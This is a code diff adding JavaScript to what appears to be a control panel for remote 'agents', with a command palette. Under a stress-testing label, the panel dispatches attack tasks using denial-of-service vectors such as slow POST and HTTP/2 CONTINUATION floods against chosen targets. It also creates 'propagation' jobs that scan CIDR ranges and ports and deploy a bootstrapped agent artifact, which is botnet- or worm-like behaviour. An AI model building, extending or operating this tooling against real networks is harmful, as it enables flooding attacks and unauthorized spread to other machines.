+ if(vector==='slowpost-chunked'){
+  let iv=n('#atk-slowpost-interval');if(!Number.isFinite(iv)||iv===0)iv=2000;payload.slow_post_interval_ms=iv;
+ }
+ if(H2_VECS.has(vector)){
+  const mode=$('#atk-h2-mode').value||'h2c-prior';payload.h2_mode=mode;
+  if(vector==='h2-continuation'){
+   let f=n('#atk-h2-cont-frames'),b=n('#atk-h2-frame-bytes');if(!Number.isFinite(f)||f===0)f=16;if(!Number.isFinite(b)||b===0)b=1024;
+   payload.h2_continuation_frames=f;payload.h2_frame_bytes=b;
+  }
+  if(mode==='tls-alpn'){
+   payload.tls_alpn=['h2'];
+   const sni=$('#atk-h2-sni').value.trim();if(sni)payload.tls_server_name=sni;
+   const ca=$('#atk-h2-ca').value.trim();if(ca)payload.tls_ca_file=ca;
+  }
+ }
+ return payload;
+}
+$('#atk-vector').addEventListener('change',describeVector);
+$('#atk-cachebust').addEventListener('change',syncAttackFields);
+$('#atk-edns0').addEventListener('change',syncAttackFields);
+$('#atk-tcp-stream').addEventListener('change',syncAttackFields);
+$('#atk-h2-mode').addEventListener('change',syncH2Mode);
+describeVector();
+async function postJson(path,body){const r=await fetch(path,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(body||{})});let j=null;try{j=await r.json()}catch{j={error:'invalid response'}}return {ok:r.ok,status:r.status,j}}
+$('#send-attack').onclick=async()=>{
+ const agent=$('#atk-agent').value,vector=$('#atk-vector').value;const rawTargets=$('#atk-target').value.trim();const targets=URL_VECS.has(vector)?urlList(rawTargets):csvList(rawTargets);const cidrs=csvList($('#atk-cidrs').value);
+ if(!agent){toast('没有在线 Agent 可执行压测',true);return}if(!targets.length){toast('请填写目标 Target',true);return}if(!cidrs.length){toast('allowed_cidrs 必填（fail-closed）',true);return}
+ const size=ZERO_SIZE_VECS.has(vector)?0:attackNum('#atk-size');
+ if(!validateAttackOptions(vector,targets))return;
+ const payload=buildAttackPayload(targets,size);
+ const out=$('#attack-out');out.innerHTML='<span class="dim">// 正在下发…</span>';$('#send-attack').disabled=true;
+ const t0=performance.now();const {ok,status,j}=await postJson('/api/task',{type:'attack',target_selector:agent,payload});const ms=Math.round(performance.now()-t0);$('#send-attack').disabled=false;
+ if(ok){watchAttackTaskId=j.id||null;toast(`已下发 attack[${vector}] → ${agent}`);out.innerHTML=`<span class="ok">✓ HTTP ${status} · ${ms}ms · 已下发，等待 Agent 回报…</span>\n<span class="key">task_id</span> ${esc(j.id||'')}\n<span class="key">state</span>   ${esc(j.state||'')}\n\n<span class="key">payload</span>\n${esc(JSON.stringify(payload,null,2))}`;setTimeout(()=>refresh(false),800);setTimeout(()=>refresh(false),3500)}else{toast('压测下发失败: '+(j.error?.message||(typeof j.error==='string'?j.error:'unknown')),true);out.innerHTML=`<span class="err">✗ HTTP ${status}</span>\n${esc(JSON.stringify(j,null,2))}`}}
+$('#clear-attack-out').onclick=()=>{watchAttackTaskId=null;$('#attack-out').innerHTML='<span class="dim">// 等待下发压测任务…</span>'};
+$('#worker-start-btn').onclick=async()=>{const out=$('#prop-out');out.innerHTML='<span class="dim">// 正在启动 Worker…</span>';const {ok,status,j}=await postJson('/api/worker/start',{worker_id:'worker-1',allowed_cidrs:'127.0.0.1/32',artifact:'artifacts/agent-bootstrapped-linux-amd64'});if(ok){toast(j.already?`Worker 已在运行 PID ${j.pid}`:`Worker 已启动 PID ${j.pid}`);out.innerHTML=`<span class="ok">✓ Worker running · PID ${esc(j.pid)}</span>\n${esc(JSON.stringify(j,null,2))}`}else{toast('Worker 启动失败',true);out.innerHTML=`<span class="err">✗ HTTP ${status}</span>\n${esc(JSON.stringify(j,null,2))}`}setTimeout(()=>refresh(false),700)};
+$('#worker-stop-btn').onclick=async()=>{const out=$('#prop-out');const {ok,status,j}=await postJson('/api/worker/stop',{});if(ok){toast(j.stopped?`Worker 已停止（PID ${j.pid}）`:'Worker 当前未运行');out.innerHTML=`<span class="ok">✓ ${j.stopped?'Worker stopped':'Worker not running'}</span>\n${esc(JSON.stringify(j,null,2))}`}else{toast('停止失败',true);out.innerHTML=`<span class="err">✗ HTTP ${status}</span>\n${esc(JSON.stringify(j,null,2))}`}setTimeout(()=>refresh(false),500)};
+const __qv=new URLSearchParams(location.search).get('view');if(__qv&&TITLES[__qv])go(__qv);
+$('#create-job-btn').onclick=async()=>{const out=$('#prop-out');const mode=$('#j-mode').value;let name=$('#j-name').value.trim();if(!name){const d=new Date();name=`web-${mode}-${pad(d.getHours())}${pad(d.getMinutes())}${pad(d.getSeconds())}`;$('#j-name').value=name}
+ const body={name,mode,protocol:$('#j-protocol').value,cidrs:$('#j-cidrs').value.trim(),ports:$('#j-ports').value.trim(),concurrency:Number($('#j-conc').value)||1,targets:$('#j-targets').value.trim(),plugin_ids:$('#j-plugins').value.trim(),artifact_path:$('#j-artifact-path').value.trim(),check_only:$('#j-checkonly').checked};out.innerHTML='<span class="dim">// 正在创建传播作业…</span>';$('#create-job-btn').disabled=true;const t0=performance.now();const {ok,status,j}=await postJson('/api/propagation/job',body);const ms=Math.round(performance.now()-t0);$('#create-job-btn').disabled=false;if(ok){toast(`传播作业已创建 ${j.id}`);out.innerHTML=`<span class="ok">✓ HTTP ${status} · ${ms}ms · 作业已入队，等待 Worker 领取</span>\n${esc(j.output||JSON.stringify(j,null,2))}`;setTimeout(()=>refresh(false),900)}else{toast('创建作业失败: '+(j.error||'unknown'),true);out.innerHTML=`<span class="err">✗ HTTP ${status}</span>\n${esc(typeof j.error==='string'?j.error:JSON.stringify(j,null,2))}`}};
+/* ================= Ctrl/Cmd+K command palette ================= */
+let paletteItems=[],paletteIndex=0,paletteReturnFocus=null;
+const PALETTE_PAGES=['overview','agents','tasks','propagation','attack','console'];
+function collectPaletteItems(q){
+ const query=String(q||'').trim().toLowerCase();
+ const hit=(...parts)=>!query||parts.filter(Boolean).join(' ').toLowerCase().includes(query);
+ const items=[];
+ PALETTE_PAGES.forEach(v=>{const t=TITLES[v];if(t&&hit(t[0],t[1],v))items.push({group:'页面',title:t[0],sub:t[1],run:()=>go(v)})});
+ [{title:'刷新数据',sub:'立即获取最新状态',kw:'refresh',run:()=>refresh(true)}].forEach(c=>{if(hit(c.title,c.sub,c.kw))items.push({group:'命令',title:c.title,sub:c.sub,run:c.run})});
+ (state?.agents||[]).filter(a=>hit(a.agent_id,a.os,a.arch,a.source_ip,a.state||'')).forEach(a=>{const on=isOnlineAgent(a);items.push({group:'Agents',title:a.agent_id,sub:`${a.os||'—'}/${a.arch||'—'} · ${a.source_ip||'—'}`,badge:on?'ONLINE':'OFFLINE',badgeClass:'state '+(on?'online':'offline'),run:()=>{go('agents');flashAgentRow(a.agent_id)}})});
+ const tasks=[...(state?.tasks||[])].sort((a,b)=>(b.created_at||0)-(a.created_at||0)||String(b.id).localeCompare(String(a.id)));
+ const matched=tasks.filter(t=>hit(t.type,t.id,t.state,t.target_selector,t.error_code));
+ matched.slice(0,query?12:7).forEach(t=>items.push({group:'任务',title:t.type||'task',sub:`${String(t.id||'').slice(0,10)} · ${t.target_selector||'—'}`,badge:t.state||'unknown',badgeClass:'state '+stateCls(t.state),run:()=>showTask(t.id)}));
+ return items;
+}
+function updatePaletteSelection(){
+ const inp=$('#palette-input');let current=null;
+ $$('#palette-list .palette-item').forEach((el,i)=>{const sel=i===paletteIndex;el.setAttribute('aria-selected',sel?'true':'false');if(sel)current=el});
+ if(current){inp.setAttribute('aria-activedescendant',current.id);current.scrollIntoView({block:'nearest'});}else inp.removeAttribute('aria-activedescendant');
+}
+function renderPalette(q){
+ paletteItems=collectPaletteItems(q);if(paletteIndex>=paletteItems.length)paletteIndex=Math.max(0,paletteItems.length-1);
+ const list=$('#palette-list'),empty=$('#palette-empty');
+ if(!paletteItems.length){list.innerHTML='';empty.hidden=false;updatePaletteSelection();return}
+ empty.hidden=true;let html='',lastGroup='';
+ paletteItems.forEach((it,i)=>{if(it.group!==lastGroup){lastGroup=it.group;html+=`<div class="palette-group-title" role="presentation">${esc(it.group)}</div>`}const badge=it.badge?`<span class="${esc(it.badgeClass||'pill gray')}">${esc(it.badge)}</span>`:'';html+=`<div class="palette-item" id="pal-opt-${i}" role="option" aria-selected="false" data-pal-index="${i}"><div class="pal-menu"><span class="pal-title">${esc(it.title)}</span>${it.sub?`<span class="pal-sub">${esc(it.sub)}</span>`:''}</div><div class="pal-right">${badge}</div></div>`});
+ list.innerHTML=html;updatePaletteSelection();
+}
+function openPalette(){
+ const dlg=$('#palette');if(dlg.open){$('#palette-input').focus();return}
+ paletteReturnFocus=document.activeElement;const inp=$('#palette-input');inp.value='';paletteIndex=0;renderPalette('');dlg.showModal();inp.focus();
+}
+function closePalette(){const dlg=$('#palette');if(dlg.open)dlg.close()}
+function runPaletteItem(i){
+ const it=paletteItems[i];if(!it)return;closePalette();
+ requestAnimationFrame(()=>{try{const p=it.run();if(p&&typeof p.catch==='function')p.catch(e=>toast('刷新失败: '+(e.message||e),true))}catch(e){toast(String(e.message||e),true)}});
+}
+function flashAgentRow(id){
+ requestAnimationFrame(()=>{const row=[...document.querySelectorAll('tr[data-agent-row]')].find(r=>r.dataset.agentRow===id);if(!row)return;row.scrollIntoView({block:'center',behavior:'smooth'});row.classList.add('row-flash');setTimeout(()=>row.classList.remove('row-flash'),1700)});
+}
+$('#palette-open').onclick=()=>openPalette();
+$('#palette-input').addEventListener('input',e=>{paletteIndex=0;renderPalette(e.target.value)});
+$('#palette-input').addEventListener('keydown',e=>{
+ if(e.key==='ArrowDown'){e.preventDefault();if(!paletteItems.length)return;paletteIndex=(paletteIndex+1)%paletteItems.length;updatePaletteSelection()}
+ else if(e.key==='ArrowUp'){e.preventDefault();if(!paletteItems.length)return;paletteIndex=(paletteIndex-1+paletteItems.length)%paletteItems.length;updatePaletteSelection()}
+ else if(e.key==='Enter'){e.preventDefault();runPaletteItem(paletteIndex)}
+ else if(e.key==='Tab'){e.preventDefault();$('#palette-input').focus()}
+});
+$('#palette-list').addEventListener('mousemove',e=>{const it=e.target.closest('.palette-item');if(!it)return;const i=Number(it.dataset.palIndex);if(Number.isInteger(i)&&i!==paletteIndex){paletteIndex=i;updatePaletteSelection()}});
+$('#palette-list').addEventListener('click',e=>{const it=e.target.closest('.palette-item');if(it)runPaletteItem(Number(it.dataset.palIndex))});
+$('#palette').addEventListener('click',e=>{if(e.target===$('#palette'))closePalette()});
+$('#palette').addEventListener('close',()=>{const f=paletteReturnFocus;paletteReturnFocus=null;if(f&&document.contains(f)){try{f.focus()}catch(e){}}});
+document.addEventListener('keydown',e=>{
+ if((e.ctrlKey||e.metaKey)&&!e.altKey&&e.key.toLowerCase()==='k'){e.preventDefault();if($('#modal').classList.contains('show'))return;openPalette();}
+});
+</script>
+<script src="/i18n-addon.js"></script>
+</body>
+</html>
